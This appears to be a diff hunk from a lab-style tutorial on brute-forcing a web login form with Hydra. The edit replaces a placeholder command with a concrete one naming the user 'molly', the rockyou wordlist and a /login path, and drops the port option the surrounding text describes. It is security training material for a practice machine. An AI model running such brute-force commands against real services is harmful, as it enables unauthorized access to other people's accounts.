@@ -891,7 +891,7 @@ hydra -l <username> -P <wordlist> MACHINE_IP http-post-form "/:username=^USER^&p
 On a side note, if the web server is listening on a non-default port number, you can explicitly specify the port number using `-s <port>`, for example:
 
 ```bash
-hydra -l <username> -P <wordlist> MACHINE_IP http-post-form "/:username=^USER^&password=^PASS^:F=incorrect" -s <port> -V
+hydra -l molly -P /usr/share/wordlists/rockyou.txt MACHINE_IP http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect"
 ```
 
 You should now have enough information to put this into practice and brute-force your credentials on the deployed machine!
